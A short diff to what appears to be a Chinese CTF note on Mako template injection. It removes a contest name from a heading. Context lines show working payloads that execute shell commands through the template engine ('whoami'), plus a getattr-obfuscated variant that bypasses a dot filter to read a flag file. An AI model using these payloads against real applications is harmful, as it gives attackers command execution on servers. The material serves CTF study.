@@ -74,7 +74,7 @@ ${__import__('os').popen('whoami').read()}
 <% context.write(__import__('os').popen('whoami').read()) %>
 ```
 
-`.` 与 `flag` 被过滤（LitCTF 风格）：
+`.` 与 `flag` 被过滤（风格）：
 
 ```python
 <%getattr(context,'write')(getattr(getattr(__import__('os'),'popen')('cat /fla*'),'read')())%>
